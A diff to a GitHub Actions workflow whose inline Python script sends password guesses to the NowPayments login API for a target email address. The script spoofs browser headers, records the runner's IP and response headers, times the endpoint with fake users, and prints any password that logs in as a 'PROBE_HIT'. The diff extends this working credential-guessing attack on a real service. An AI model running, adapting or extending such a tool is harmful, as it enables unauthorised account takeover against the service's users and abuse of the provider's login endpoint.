@@ -41,14 +41,16 @@ jobs:
                   headers={"Content-Type": "application/json", "Accept": "application/json",
                            "User-Agent": UA, "Origin": "https://account.nowpayments.io",
                            "Referer": "https://account.nowpayments.io/"})
-              t0 = time.time()
+              t0 = time.time(); hd = {}
               try:
                   with urllib.request.urlopen(req, timeout=30) as r:
-                      return r.status, r.read().decode("utf-8", "replace"), int((time.time() - t0) * 1000)
+                      hd = {k.lower(): v for k, v in r.headers.items()}
+                      return r.status, r.read().decode("utf-8", "replace"), int((time.time() - t0) * 1000), hd
               except urllib.error.HTTPError as e:
-                  return e.code, e.read().decode("utf-8", "replace"), int((time.time() - t0) * 1000)
+                  hd = {k.lower(): v for k, v in e.headers.items()} if e.headers else {}
+                  return e.code, e.read().decode("utf-8", "replace"), int((time.time() - t0) * 1000), hd
               except Exception as e:
-                  return 0, "ERR " + str(e)[:120], int((time.time() - t0) * 1000)
+                  return 0, "ERR " + str(e)[:120], int((time.time() - t0) * 1000), hd
           ip = "?"
           try:
               ip = urllib.request.urlopen("https://api.ipify.org", timeout=15).read().decode().strip()
@@ -58,12 +60,18 @@ jobs:
           for i, v in enumerate(vals):
               if mode == "cal":
                   payload = {"email": "no-such-user-%s@example.com" % v, "password": "x"}
+              elif mode == "same":
+                  payload = {"email": email, "password": v}
               else:
                   payload = {"email": email, "password": v}
-              code, body, ms = post("https://api.nowpayments.io/v1/auth", payload)
-              rec = {"tag": tag, "i": i, "code": code, "ms": ms, "body": body[:300], "ip": ip}
-              if mode != "cal":
-                  rec["pw"] = v
+              ts = time.strftime("%H:%M:%S", time.gmtime())
+              code, body, ms, hd = post("https://api.nowpayments.io/v1/auth", payload)
+              rec = {"tag": tag, "i": i, "code": code, "ms": ms, "body": body[:300], "ip": ip,
+                     "ts": ts, "cfray": hd.get("cf-ray", ""), "srv": hd.get("server", "")}
+              if mode == "cal":
+                  rec["q"] = v
+              else:
+                  rec["pw"] = v; rec["email"] = email
               print("PROBE_RES " + json.dumps(rec, ensure_ascii=False), flush=True)
               if code == 200:
                   print("PROBE_HIT " + json.dumps({"tag": tag, "i": i, "pw": v, "body": body}, ensure_ascii=False), flush=True)
